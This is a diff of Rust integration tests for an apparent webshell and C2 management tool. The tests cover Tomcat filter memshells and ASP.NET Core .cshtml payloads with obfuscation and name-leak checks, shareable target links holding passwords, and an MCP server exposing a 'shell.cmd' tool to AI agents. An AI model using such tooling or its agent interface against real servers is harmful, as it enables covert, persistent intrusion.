@@ -480,13 +480,36 @@ fn storage_temp_dir_shell_crud_and_secret_preservation() {
         assert!(saved.auth.has_runtime_key);
         assert!(saved.proxy.has_credentials);
 
-        // Update with empty secrets via to_editable_profile() preserves existing secrets.
-        let mut edit = saved.to_editable_profile();
+        // Edit dialog loads the full profile with real secrets.
+        let mut edit = handle
+            .get_shell_full(saved.id.clone())
+            .wait_blocking()
+            .unwrap();
+        assert_eq!(edit.auth.password, p.auth.password);
+        assert_eq!(edit.auth.secret_key, p.auth.secret_key);
         edit.remark = "updated-remark".to_string();
         let updated = handle.save_shell(edit).wait_blocking().unwrap();
         assert_eq!(updated.remark, "updated-remark");
         assert!(updated.auth.has_password);
         assert!(updated.auth.has_secret_key);
+
+        // Clearing a secret in the edit form is honored (no silent keep-existing merge).
+        let mut cleared = handle
+            .get_shell_full(updated.id.clone())
+            .wait_blocking()
+            .unwrap();
+        cleared.auth.password.clear();
+        let cleared_saved = handle.save_shell(cleared).wait_blocking().unwrap();
+        assert!(!cleared_saved.auth.has_password);
+        assert!(cleared_saved.auth.has_secret_key);
+        // Restore password so later assertions cover both secrets.
+        let mut restored = handle
+            .get_shell_full(cleared_saved.id.clone())
+            .wait_blocking()
+            .unwrap();
+        restored.auth.password = "p@ss".to_string();
+        let restored_saved = handle.save_shell(restored).wait_blocking().unwrap();
+        assert!(restored_saved.auth.has_password);
 
         // Notes roundtrip.
         handle
@@ -843,6 +866,14 @@ fn generator_catalog_compose_and_save() {
 
     let cat = handle.generator_catalog().wait_blocking().unwrap();
     assert!(cat.templates.iter().any(|t| t == "wsnext/java/payload.tpl"));
+    assert!(cat
+        .templates
+        .iter()
+        .any(|t| t == "wsnext/java/memshell/payload.tpl"));
+    assert!(cat
+        .templates
+        .iter()
+        .any(|t| t == "wsnext/net_core/payload.tpl"));
     assert!(!cat.templates.iter().any(|t| t.starts_with("java/")));
     assert!(!cat.templates.iter().any(|t| t.starts_with("nodejs/")));
     assert!(!cat
@@ -1062,6 +1093,173 @@ fn generator_catalog_compose_and_save() {
         .wait_blocking();
     assert!(wrong_ext.is_err(), "C# template must reject .jsp output");
 
+    // Java memshell template routes to the profile-bound memshell generator.
+    let mut ms_vars = BTreeMap::new();
+    ms_vars.insert("key".to_string(), "test-key".to_string());
+    ms_vars.insert("pass".to_string(), "test-pass".to_string());
+    ms_vars.insert("memshell_container".to_string(), "tomcat".to_string());
+    ms_vars.insert("memshell_component".to_string(), "filter".to_string());
+    ms_vars.insert(
+        "memshell_url_pattern".to_string(),
+        "/api/ms-test".to_string(),
+    );
+    ms_vars.insert("memshell_output_format".to_string(), "class".to_string());
+    let ms = handle
+        .generate_payload(GeneratePayloadRequest {
+            template: "wsnext/java/memshell/payload.tpl".to_string(),
+            codec: Some("xor".to_string()),
+            c2_profile: Some("default_json".to_string()),
+            obfuscate: false,
+            csharp_obfuscate: None,
+            processor: None,
+            filename: Some("tomcat_filter.class".to_string()),
+            vars: ms_vars.clone(),
+            replacements: Vec::new(),
+        })
+        .wait_blocking()
+        .unwrap();
+    assert_eq!(ms.filename, "tomcat_filter.class");
+    assert!(ms.data.starts_with(&[0xCA, 0xFE, 0xBA, 0xBE]));
+    assert!(ms.preview.is_none());
+    let ms_text = String::from_utf8_lossy(&ms.data);
+    assert!(ms_text.contains("/api/ms-test"));
+    assert!(!ms_text.to_ascii_lowercase().contains("glutton"));
+    let info_val = |label: &str| {
+        ms.generation_info
+            .iter()
+            .find(|e| e.label == label)
+            .map(|e| e.value.as_str())
+            .unwrap_or_else(|| panic!("missing memshell generation info: {label}"))
+    };
+    assert_eq!(info_val("中间件"), "Tomcat");
+    assert_eq!(info_val("组件类型"), "Filter");
+    assert_eq!(info_val("请求路径"), "/api/ms-test");
+    assert!(!info_val("组件名称").is_empty());
+    assert!(!info_val("触发请求头").is_empty());
+    assert_eq!(info_val("输出格式"), "Class (.class)");
+    assert!(info_val("Runtime Key").starts_with("wx_"));
+    assert_eq!(info_val("流量配置"), "default_json");
+    assert_eq!(info_val("输出文件"), "tomcat_filter.class");
+
+    ms_vars.insert("memshell_output_format".to_string(), "base64".to_string());
+    let ms_b64 = handle
+        .generate_payload(GeneratePayloadRequest {
+            template: "wsnext/java/memshell/payload.tpl".to_string(),
+            codec: Some("xor".to_string()),
+            c2_profile: Some("default_json".to_string()),
+            obfuscate: false,
+            csharp_obfuscate: None,
+            processor: None,
+            filename: Some("tomcat_filter.txt".to_string()),
+            vars: ms_vars.clone(),
+            replacements: Vec::new(),
+        })
+        .wait_blocking()
+        .unwrap();
+    let ms_b64_text = ms_b64.preview.clone().unwrap_or_default();
+    let decoded = base64::engine::general_purpose::STANDARD
+        .decode(ms_b64_text.trim())
+        .unwrap();
+    assert!(decoded.starts_with(&[0xCA, 0xFE, 0xBA, 0xBE]));
+
+    let ms_no_profile = handle
+        .generate_payload(GeneratePayloadRequest {
+            template: "wsnext/java/memshell/payload.tpl".to_string(),
+            codec: Some("xor".to_string()),
+            c2_profile: None,
+            obfuscate: false,
+            csharp_obfuscate: None,
+            processor: None,
+            filename: Some("tomcat_filter.class".to_string()),
+            vars: ms_vars,
+            replacements: Vec::new(),
+        })
+        .wait_blocking();
+    assert!(
+        ms_no_profile.is_err(),
+        "memshell generation requires a C2 profile"
+    );
+
+    // .NET Core (.cshtml) template routes to the ASP.NET Core generator.
+    let nc = handle
+        .generate_payload(GeneratePayloadRequest {
+            template: "wsnext/net_core/payload.tpl".to_string(),
+            codec: Some("xor".to_string()),
+            c2_profile: Some("default_json".to_string()),
+            obfuscate: false,
+            csharp_obfuscate: None,
+            processor: None,
+            filename: Some("netcore.cshtml".to_string()),
+            vars: cs_vars.clone(),
+            replacements: Vec::new(),
+        })
+        .wait_blocking()
+        .unwrap();
+    assert_eq!(nc.filename, "netcore.cshtml");
+    let nc_text = nc.preview.clone().unwrap_or_default();
+    assert!(nc_text.starts_with(
+        "@page
+@attribute [Microsoft.AspNetCore.Mvc.IgnoreAntiforgeryToken]"
+    ));
+    assert!(nc_text.contains("System.Runtime.Loader.AssemblyLoadContext.Default.LoadFromStream"));
+    assert!(nc_text.contains("Response.Body.WriteAsync("));
+    assert!(
+        !nc_text.to_ascii_lowercase().contains("wsnext"),
+        ".NET Core payload leaked wsnext"
+    );
+    let nc_obf = handle
+        .generate_payload(GeneratePayloadRequest {
+            template: "wsnext/net_core/payload.tpl".to_string(),
+            codec: Some("xor".to_string()),
+            c2_profile: Some("default_json".to_string()),
+            obfuscate: true,
+            csharp_obfuscate: Some(CSharpObfuscateOptions::default()),
+            processor: None,
+            filename: Some("netcore_obf.cshtml".to_string()),
+            vars: cs_vars.clone(),
+            replacements: Vec::new(),
+        })
+        .wait_blocking()
+        .unwrap();
+    let nc_obf_text = nc_obf.preview.clone().unwrap_or_default();
+    assert!(nc_obf_text
+        .contains("System.Text.Encoding.UTF8.GetString(System.Convert.FromBase64String(\""));
+    assert!(!nc_obf_text.to_ascii_lowercase().contains("wsnext"));
+    let nc_wrong_ext = handle
+        .generate_payload(GeneratePayloadRequest {
+            template: "wsnext/net_core/payload.tpl".to_string(),
+            codec: Some("xor".to_string()),
+            c2_profile: Some("default_json".to_string()),
+            obfuscate: false,
+            csharp_obfuscate: None,
+            processor: None,
+            filename: Some("netcore.aspx".to_string()),
+            vars: cs_vars.clone(),
+            replacements: Vec::new(),
+        })
+        .wait_blocking();
+    assert!(
+        nc_wrong_ext.is_err(),
+        ".NET Core template must reject .aspx output"
+    );
+    let cs_wrong_ext = handle
+        .generate_payload(GeneratePayloadRequest {
+            template: "wsnext/csharp/payload.tpl".to_string(),
+            codec: Some("xor".to_string()),
+            c2_profile: Some("default_json".to_string()),
+            obfuscate: false,
+            csharp_obfuscate: None,
+            processor: None,
+            filename: Some("netcore.cshtml".to_string()),
+            vars: cs_vars.clone(),
+            replacements: Vec::new(),
+        })
+        .wait_blocking();
+    assert!(
+        cs_wrong_ext.is_err(),
+        "C# template must reject .cshtml output"
+    );
+
     let reg = handle
         .register_template("custom/hello.txt", b"hi {{name}}".to_vec())
         .wait_blocking()
@@ -1084,6 +1282,14 @@ fn c2_profile_yaml_validate_save_list_delete() {
 
     let samples = handle.sample_c2_profiles();
     assert!(!samples.is_empty());
+    // Built-in profiles are usable directly (e.g. target form dropdown) without saving.
+    let available = handle.list_available_c2_profiles().wait_blocking().unwrap();
+    assert!(available.contains(&samples[0].name));
+    assert!(!handle
+        .list_c2_profiles()
+        .wait_blocking()
+        .unwrap()
+        .contains(&samples[0].name));
     let summary = handle
         .validate_c2_profile(&samples[0].name, &samples[0].body)
         .wait_blocking()
@@ -1286,12 +1492,112 @@ fn system_health_audit_settings_and_mcp_metadata() {
     assert!(!mcp.read_only);
     assert!(mcp.tools.iter().any(|t| t.name == "shell.cmd"));
     assert!(mcp.tools.iter().any(|t| t.name == "diag.echo"));
-    assert!(mcp
-        .desktop_port_disabled_note
-        .contains("桌面端不监听外部端口"));
+    assert!(mcp.desktop_port_disabled_note.contains("内置 MCP 服务"));
 
     let audit = handle.list_audit(20).wait_blocking().unwrap();
     assert!(!audit.is_empty());
+}
+
+#[test]
+fn mcp_embedded_start_stop_and_generate_config() {
+    use std::io::{Read, Write};
+
+    let dir = TempDirGuard::new("mcp-embed");
+    let handle = BackendHandle::new_with_dir(dir.path().to_path_buf()).unwrap();
+    login_admin(&handle);
+
+    let port = std::net::TcpListener::bind("127.0.0.1:0")
+        .unwrap()
+        .local_addr()
+        .unwrap()
+        .port();
+    let started = handle
+        .mcp_start("127.0.0.1", port, false)
+        .wait_blocking()
+        .unwrap();
+    assert!(started.running);
+    assert_eq!(started.bind_host, "127.0.0.1");
+    assert_eq!(started.bind_port, port);
+    assert_eq!(started.endpoint_url, format!("http://127.0.0.1:{port}/mcp"));
+    assert!(started.token.starts_with("gm_"));
+    assert!(started.last_error.is_none());
+
+    let generated = handle
+        .mcp_generate_config("127.0.0.1", port, false)
+        .wait_blocking()
+        .unwrap();
+    assert!(generated.config_path.ends_with("mcp-config.json"));
+    let saved_json = std::fs::read_to_string(&generated.config_path).unwrap();
+    assert!(saved_json.contains(&generated.token));
+    assert!(saved_json.contains(&format!("http://127.0.0.1:{port}/mcp")));
+    assert!(saved_json.contains("Bearer "));
+
+    let body = r#"{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-03-26"}}"#;
+    let req = format!(
+        "POST /mcp HTTP/1.1\r\nHost: 127.0.0.1:{port}\r\nAuthorization: Bearer {}\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+        generated.token,
+        body.len(),
+        body
+    );
+    let mut stream = std::net::TcpStream::connect(("127.0.0.1", port)).unwrap();
+    stream.write_all(req.as_bytes()).unwrap();
+    let mut resp = String::new();
+    stream.read_to_string(&mut resp).unwrap();
+    assert!(resp.contains("200 OK"), "response: {resp}");
+    assert!(resp.contains("serverInfo"), "response: {resp}");
+
+    // Missing bearer token is rejected.
+    let bad = format!(
+        "POST /mcp HTTP/1.1\r\nHost: 127.0.0.1:{port}\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+        body.len(),
+        body
+    );
+    let mut stream = std::net::TcpStream::connect(("127.0.0.1", port)).unwrap();
+    stream.write_all(bad.as_bytes()).unwrap();
+    let mut resp = String::new();
+    stream.read_to_string(&mut resp).unwrap();
+    assert!(resp.contains("401"), "response: {resp}");
+
+    // Disabling a tool removes it from the live MCP tools/list immediately.
+    let toggled = handle
+        .mcp_set_tool_enabled("shell.cmd", false)
+        .wait_blocking()
+        .unwrap();
+    assert!(toggled.disabled_tools.iter().any(|t| t == "shell.cmd"));
+    let list_body = r#"{"jsonrpc":"2.0","id":2,"method":"tools/list"}"#;
+    let list_req = format!(
+        "POST /mcp HTTP/1.1\r\nHost: 127.0.0.1:{port}\r\nAuthorization: Bearer {}\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+        generated.token,
+        list_body.len(),
+        list_body
+    );
+    let mut stream = std::net::TcpStream::connect(("127.0.0.1", port)).unwrap();
+    stream.write_all(list_req.as_bytes()).unwrap();
+    let mut resp = String::new();
+    stream.read_to_string(&mut resp).unwrap();
+    assert!(resp.contains("200 OK"), "response: {resp}");
+    assert!(resp.contains("\"health\""), "response: {resp}");
+    assert!(!resp.contains("\"shell.cmd\""), "response: {resp}");
+    let reenabled = handle
+        .mcp_set_tool_enabled("shell.cmd", true)
+        .wait_blocking()
+        .unwrap();
+    assert!(!reenabled.disabled_tools.iter().any(|t| t == "shell.cmd"));
+
+    // Changing bind/port while running is refused; policy/token changes restart cleanly.
+    let refused = handle
+        .mcp_generate_config("127.0.0.1", port.wrapping_add(1).max(1), false)
+        .wait_blocking();
+    assert!(refused.is_err());
+    let policy = handle.mcp_set_read_only(true).wait_blocking().unwrap();
+    assert!(policy.running && policy.read_only);
+    let regenerated = handle.mcp_regenerate_token().wait_blocking().unwrap();
+    assert!(regenerated.running);
+    assert_ne!(regenerated.token, started.token);
+
+    let stopped = handle.mcp_stop().wait_blocking().unwrap();
+    assert!(!stopped.running);
+    assert!(std::net::TcpStream::connect(("127.0.0.1", port)).is_err());
 }
 
 #[test]
@@ -1397,4 +1703,94 @@ fn cat_doc(handle: &BackendHandle, name: &str) -> String {
         .find(|p| p.name == name)
         .map(|p| p.body)
         .unwrap_or_else(|| panic!("sample profile missing: {name}"))
+}
+
+#[test]
+fn shell_share_link_roundtrip_is_compact() {
+    let dir = TempDirGuard::new("share");
+    let handle = BackendHandle::new_with_dir(dir.path().to_path_buf()).unwrap();
+    login_admin(&handle);
+
+    let saved = handle
+        .save_shell(ShellProfile {
+            url: "http://10.0.0.8:8080/api/".into(),
+            runtime: RuntimeKind::Java,
+            c2_profile: "default_json".into(),
+            remark: "shared-target".into(),
+            auth: ShellAuth {
+                password: "share-pass".into(),
+                secret_key: "share-key-012345".into(),
+                runtime_key: String::new(),
+            },
+            headers: vec![("X-Test".into(), "abc".into())],
+            ..Default::default()
+        })
+        .wait_blocking()
+        .unwrap();
+
+    let link = handle
+        .share_shell_link(saved.id.clone())
+        .wait_blocking()
+        .unwrap();
+    assert!(link.starts_with("wsnext://shell/"), "{link}");
+    assert!(
+        link.len() < 300,
+        "share link too long: {} ({link})",
+        link.len()
+    );
+
+    let dir2 = TempDirGuard::new("share-import");
+    let handle2 = BackendHandle::new_with_dir(dir2.path().to_path_buf()).unwrap();
+    login_admin(&handle2);
+    let imported = handle2
+        .import_shell_link(link.clone())
+        .wait_blocking()
+        .unwrap();
+    assert_eq!(imported.url, "http://10.0.0.8:8080/api/");
+    assert_eq!(imported.runtime, RuntimeKind::Java);
+    assert_eq!(imported.c2_profile, "default_json");
+    assert_eq!(imported.remark, "shared-target");
+    assert_eq!(imported.auth.password, "share-pass");
+    assert_eq!(imported.auth.secret_key, "share-key-012345");
+
+    // Pasting surrounding text still finds the link.
+    let imported_again = handle2
+        .import_shell_link(format!("请导入这个目标: {link} 谢谢"))
+        .wait_blocking()
+        .unwrap();
+    assert_eq!(imported_again.auth.password, "share-pass");
+
+    // Missing custom profile on the receiver gives a clear validation error.
+    let custom = handle
+        .save_shell(ShellProfile {
+            url: "http://10.0.0.9:8080/api/".into(),
+            runtime: RuntimeKind::Java,
+            c2_profile: "share_missing_profile".into(),
+            ..Default::default()
+        })
+        .wait_blocking()
+        .unwrap();
+    let link_custom = handle
+        .share_shell_link(custom.id.clone())
+        .wait_blocking()
+        .unwrap();
+    let err = handle2
+        .import_shell_link(link_custom)
+        .wait_blocking()
+        .unwrap_err();
+    assert!(err.to_string().contains("share_missing_profile"), "{err}");
+
+    // Invalid links are rejected with validation errors.
+    assert!(matches!(
+        handle2
+            .import_shell_link("http://example.com".to_string())
+            .wait_blocking(),
+        Err(BackendError::Validation(_))
+    ));
+    assert!(matches!(
+        handle2
+            .import_shell_link("wsnext://shell/not-base64!!".to_string())
+            .wait_blocking(),
+        Err(BackendError::Validation(_))
+    ));
 }
